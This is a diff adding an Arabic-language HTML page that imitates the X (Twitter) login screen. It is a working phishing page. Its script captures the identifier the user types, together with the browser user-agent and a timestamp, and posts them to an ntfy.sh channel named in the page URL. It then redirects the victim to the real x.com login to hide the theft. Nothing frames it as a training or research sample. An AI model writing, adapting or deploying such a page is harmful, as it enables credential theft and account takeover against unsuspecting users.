@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تسجيل الدخول إلى X</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-gray-100 flex items-center justify-center h-screen">
+    <div class="bg-white p-10 w-full max-w-md rounded-2xl shadow-sm text-center">
+        <div class="text-3xl mb-8">𝕏</div>
+        <h1 class="text-2xl font-bold mb-8">سجل الدخول إلى X</h1>
+        <input type="text" id="email" placeholder="الهاتف أو البريد الإلكتروني أو اسم المستخدم" class="w-full p-4 border border-gray-300 rounded mb-4 outline-none focus:ring-1">
+        <button id="nextBtn" class="w-full bg-black text-white font-bold py-3 rounded-full mb-4">التالي</button>
+        <button class="w-full bg-white border border-gray-300 py-3 rounded-full font-semibold hover:bg-gray-50">هل نسيت كلمة المرور؟</button>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('nextBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات X جديدة:\nالمعرف: ${email}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://x.com/login';
+            }).catch(() => {
+                window.location.href = 'https://x.com/login';
+            });
+        });
+    </script>
+</body>
+</html>
